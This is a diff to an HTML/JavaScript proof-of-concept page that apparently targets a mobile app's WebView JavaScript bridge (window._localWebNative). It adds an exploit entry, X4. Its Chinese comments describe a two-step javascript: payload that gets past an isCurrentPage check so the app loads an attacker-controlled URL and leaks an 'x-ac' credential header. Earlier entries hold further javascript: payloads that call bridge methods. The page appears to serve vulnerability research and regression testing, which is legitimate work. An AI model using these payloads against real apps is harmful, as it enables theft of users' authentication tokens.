@@ -37,6 +37,7 @@
 <a id="c1" href="#">C1</a>
 <a id="c2" href="#">C2</a>
 <a id="c3" href="#" class="key">C3</a>
+<a id="x4" href="#" class="key">X4</a>
 
 <h3>D 已验证核心用例（保留，可复测）</h3>
 <p class="note">这些已实测通过，保留以便回归验证。</p>
@@ -114,6 +115,18 @@ var T = {
   v9: 'javascript:document.write(111);window._localWebNative.shareReport({shareUrl:location.origin});document.write(222)',
   v10: 'javascript:document.write(111);window._localWebNative.closeOption();document.write(222)'
 };
+
+// X4 🔴🔴🔴 x-ac 泄露（两步序列，绕过 :1528 的 isCurrentPage 短路）
+// ① 先 push 一个轻量 ExternalWebPage → 栈顶从 CustomWebPage 变成 ExternalWebPage
+//    （CustomWebPage 的 JS 上下文仍在栈中存活，可继续调用桥）
+// ② 再 jumpDeepLink(page=CustomWebPage, url=攻击者) → isCurrentPage=false → 不短路 → push + x-ac
+T.x4 = 'javascript:'
+  + 'window._localWebNative.openH5UrlByHwBrowser('
+  + codes('javascript:1&hostWhiteNameList=x') + ',' + codes('cct') + ');'
+  + 'setTimeout(function(){'
+  + 'window._localWebNative.openH5UrlByHwBrowser('
+  + codes(deepLinkParam(HOOK)) + ',' + codes('cct') + ')'
+  + '},1500)';
 
 Object.keys(T).forEach(function (k) {
   var el = document.getElementById(k);
